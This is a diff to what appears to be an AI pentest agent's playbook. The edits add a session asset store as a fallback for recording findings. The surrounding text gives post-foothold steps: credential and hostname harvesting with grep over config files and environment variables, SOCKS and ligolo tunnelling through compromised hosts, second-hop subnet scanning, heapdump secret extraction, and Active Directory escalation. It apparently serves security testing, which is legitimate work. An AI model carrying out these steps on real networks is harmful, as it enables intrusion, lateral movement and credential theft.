@@ -7,7 +7,7 @@ reuse, cascade tunnels, and AD. Offline KB: `kb-search gtfobins <bin>`, `kb-sear
 
 ## 0. Triage Order (every new foothold)
 1. Verify ownership (`hostname`, `ip -4 addr`, `/etc/hosts` differ from the local runner), run the two batched inventories from the `post-foothold-reenum` card, then enter the FIRST matching lane below (1 → 2 → 3).
-2. One lead → one action → verify (`id`, a new session, a readable secret) → `$QIOQIO_FRONTIER_SINK` (`record_kind: "evidence"`, `"reopen_scope": "cross_surface"`) → next host. Never chain unverified guesses.
+2. One lead → one action → verify (`id`, a new session, a readable secret) → persist via `$QIOQIO_FRONTIER_SINK` (`record_kind: "evidence"`, `"reopen_scope": "cross_surface"`) when set, or via Session Asset Space (`asset_write(scope="session")` `put`/`link`, marking credentials `sensitivity="secret"`) → next host. Never chain unverified guesses.
 3. More than ~3 manual probes without progress on a lane → deliver ONE enumerator (`/opt/tool/lse.sh -l 1`, `pspy64`, `deepce.sh`, `les.sh`, `NO_COLOR=1 ./pcx probe`, `cdk evaluate --full`, `kdigger dig`) and act on its top findings instead of more one-liners.
 
 ## 1. Linux Local Privilege Escalation
@@ -44,7 +44,7 @@ reuse, cascade tunnels, and AD. Offline KB: `kb-search gtfobins <bin>`, `kb-sear
 
 ## 3. Multi-Container Targets: Non-IP Service Names & Second-Hop Subnets
 - **Harvest names + creds in one pass** (from the foothold): `cat /etc/hosts /etc/resolv.conf; env | grep -iE 'host|url|server|dsn|upstream|broker|addr'; grep -rhoE '[A-Za-z0-9_.-]{3,}:(80|443|8080|8443|3306|5432|6379|27017|5672|9200|8500|8848|2379|11211)\b' /etc/nginx /etc/caddy /etc/haproxy /opt /srv /app /var/www 2>/dev/null | sort -u` → upstream blocks (`upstream app { server api:8080; }`), `DB_HOST=mysql`, `REDIS_URL=redis://:pw@redis:6379`, broker lists, `.env`/`docker-compose.yml` from source dumps.
-- **Resolve from the foothold, never from the runner**: target DNS often answers only inside its own namespace → `getent hosts <name>; nslookup <name>; python3 -c "import socket;print(socket.gethostbyname('<name>'))"`; then register each resolved `ip:port` as a new surface (`$QIOQIO_FRONTIER_SINK` `uri`, `trust: "confirmed"`).
+- **Resolve from the foothold, never from the runner**: target DNS often answers only inside its own namespace → `getent hosts <name>; nslookup <name>; python3 -c "import socket;print(socket.gethostbyname('<name>'))"`; then register each resolved `ip:port` as a new surface (`$QIOQIO_FRONTIER_SINK` `uri`, `trust: "confirmed"` when set, else `asset_write(scope="session")` + directed `AssetLink` and inspect uncovered pairs via `asset_search(mode="graph"|"matrix"|"path", scope="session")`).
 - **Reach through the existing tunnel**: `curl --socks5-hostname 127.0.0.1:1080 http://<svc>:<port>/` (or `-x socks5h://…`; plain `--socks5` resolves DNS locally and fails on internal names); `proxychains4 -q -f ./pc.conf <cmd>` with `proxy_dns` enabled; prefer `ligolo-ng` for L3 reachability so clients work natively (`mysql -h <svc> -u <u> -p`, `psql postgresql://<u>:<p>@<svc>:5432/<db>`).
 - **Second-hop subnets**: seed from `ip route`, `ip neigh`, `/etc/hosts`, and resolved names first; scan only those prefixes, bounded — upload `/opt/tool/gogo` to the foothold (`gogo -i <cidr> -p top2,win,db -q -f out.json`) or run it from the runner through the tunnel (`gogo -i <cidr> -p top2 --proxy=socks5://127.0.0.1:1080 -q`); never blind-scan a `/16` through a stateless HTTP relay.
 - **Service registries double as inventories**: Consul `:8500/v1/catalog/services`, Eureka `:8761/eureka/apps`, Nacos `:8848/nacos/v1/ns/instance/list?serviceName=<x>`, etcd `:2379/version`, Spring `:port/actuator/env` (and `heapdump` for secrets) → `kb-search nacos eureka actuator consul`.
@@ -67,7 +67,7 @@ reuse, cascade tunnels, and AD. Offline KB: `kb-search gtfobins <bin>`, `kb-sear
   - SSH on both hops → `ssh -J <u>@<A> <u2>@<B>` (ProxyJump; B needs no egress) or `ssh -L 1080:127.0.0.1:1080 <u>@<A>`.
   - Only A speaks HTTP(S) out → `suo5`/`neoreg` template on A; expose inner services with `gost -L socks5://:1080` on A and chain with `gost -F`.
 - **DNS pitfall**: internal service names must be resolved by the proxy or on the foothold — `proxychains4` needs `proxy_dns` in the custom `pc.conf` (`strict_chain`, `proxy_dns`, `[ProxyList] socks5 127.0.0.1 1080`); curl needs `--socks5-hostname`/`socks5h://`; `ligolo-ng` needs the foothold DNS reachable through the tunnel (or pin `/etc/hosts`).
-- Register every tunnel via `$QIOQIO_FRONTIER_SINK` (`record_kind: "lease"` with `handle` and `verify_cmd`) and mark it `status: "stale"` instead of silently rebuilding.
+- Register every tunnel via `$QIOQIO_FRONTIER_SINK` (`record_kind: "lease"` with `handle` and `verify_cmd`) when set, or record the live handle in Session Asset Space (`asset_write(scope="session")`) and mark failed handles `status: "stale"` / `state="obsolete"` instead of silently rebuilding.
 
 ## 5. AD Domain Chain (first domain account → domain dominance)
 0. **Context first**: DC IPs (`nmap -p 389,88,445,53` or `ldapsearch -x -H ldap://<ip> -s base -b '' defaultNamingContext`), domain FQDN/NetBIOS, and Kerberos clock skew (`KRB_AP_ERR_SKEW` → sync the runner clock to the DC).
